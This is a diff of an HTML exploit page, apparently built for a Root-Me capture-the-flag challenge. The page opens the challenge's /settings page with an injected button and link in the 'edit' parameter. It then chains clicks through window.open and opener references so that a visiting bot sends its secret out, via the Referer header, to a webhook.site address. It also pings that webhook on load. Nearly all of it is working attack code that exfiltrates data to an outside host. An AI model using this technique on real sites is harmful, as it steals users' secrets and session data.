@@ -1,23 +1,25 @@
-<!doctype html><html><head><meta charset="utf-8"></head><body>
-<iframe name="mainframe" style="display:none"></iframe>
-<iframe name="execframe" style="display:none"></iframe>
-<script>
+<!doctype html><html><head><meta charset="utf-8"></head><body>M<script>
 var CH = 'http://challenge01.root-me.org:58010';
 var WH = '//webhook.site/87a18de0-411b-44b4-a877-a5bf7d257fb2/';
-var INJ2 = '<a id=leak href="' + WH + '?x=1" referrerpolicy="unsafe-url">L</a>';
-var INJ  = '<button id=go type=submit form=editSecret formmethod=get formaction=/settings name=edit value=\'' + INJ2 + '\'>go</button>';
+var step = new URLSearchParams(location.search).get('step');
 
-var mainframe = document.getElementsByName('mainframe')[0];
-var execframe = document.getElementsByName('execframe')[0];
+if (!step) {
+  // ping de diagnostic : confirme que le bot a bien chargé la page
+  fetch(WH + '?loaded=1').catch(function(){});
 
-mainframe.src = CH + '/settings?edit=' + encodeURIComponent(INJ);
+  var INJ2 = '<a id=leak href="' + WH + '?x=1" referrerpolicy="unsafe-url">L</a>';
+  var INJ  = '<button id=go type=submit form=editSecret formmethod=get formaction=/settings name=edit value=\'' + INJ2 + '\'>go</button>';
 
-setTimeout(function(){
-  execframe.src = CH + '/settings?edit=parent.mainframe.go.click';
-}, 2500);
+  var P1 = window.open(CH + '/settings?edit=' + encodeURIComponent(INJ), 'P1');
 
-setTimeout(function(){
-  execframe.src = CH + '/settings?edit=parent.mainframe.leak.click';
-}, 7000);
-</script>
-</body></html>
+  setTimeout(function(){
+    var P2 = window.open(CH + '/settings?edit=opener.go.click', 'P2');
+    if (P2) P2.opener = P1;
+  }, 2500);
+
+  setTimeout(function(){
+    var P3 = window.open(CH + '/settings?edit=opener.leak.click', 'P3');
+    if (P3) P3.opener = P1;
+  }, 7000);
+}
+</script></body></html>
